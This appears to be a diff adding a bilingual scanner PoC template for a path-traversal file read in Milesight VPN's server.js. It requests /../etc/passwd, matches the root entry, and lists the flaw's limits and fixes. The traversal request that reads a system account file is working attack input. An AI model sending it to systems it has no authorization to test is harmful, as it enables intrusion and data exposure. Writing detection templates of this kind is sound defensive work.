@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0488
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /../etc/passwd
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 以路径穿越请求 /etc/passwd，验证 HTTP 服务是否未规范化上级目录
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: 'root:[x*]?:0:0:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Milesight VPN server.js 任意文件读取
+    Description: |-
+      Milesight VPN 的 node.js HTTP 服务（server.js）未对请求路径做规范化：GET /../etc/passwd
+      可穿越到服务器根目录读取任意文件（结合静态文件服务逻辑直接回显文件内容）。
+      （**文件内容判定**）：GET /../etc/passwd 响应命中 root:x:0:0: 即判定路径穿越读取成立。
+      已知边界：仅在 server.js 未做 path normalize 的版本成立；部分反代/网关会规范化 .. 导致漏报；
+      只读探测，无变更行为。
+    Solution: 升级 Milesight VPN 到官方修复版本；server.js 对路径做 normalize 并白名单静态目录；VPN 管理端口不对外网开放。
+    AffectedProducts: Milesight VPN
+  en:
+    Name: Milesight VPN server.js Arbitrary File Read
+    Description: |-
+      The node.js HTTP service (server.js) of Milesight VPN does not normalize request paths:
+      GET /../etc/passwd traverses to the server root and reads arbitrary files (the static file handler echoes
+      the content directly).
+      Judgment basis (**file content judgment**): a GET /../etc/passwd response containing root:x:0:0: confirms
+      the traversal read.
+      Known limitations: only versions without path normalization in server.js are affected; some reverse
+      proxies normalize .. and cause misses; read-only probe.
+    Solution: Upgrade Milesight VPN to the official fixed version; normalize paths in server.js and whitelist the static directory; keep the VPN management port off the public internet.
+    AffectedProducts: Milesight VPN
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
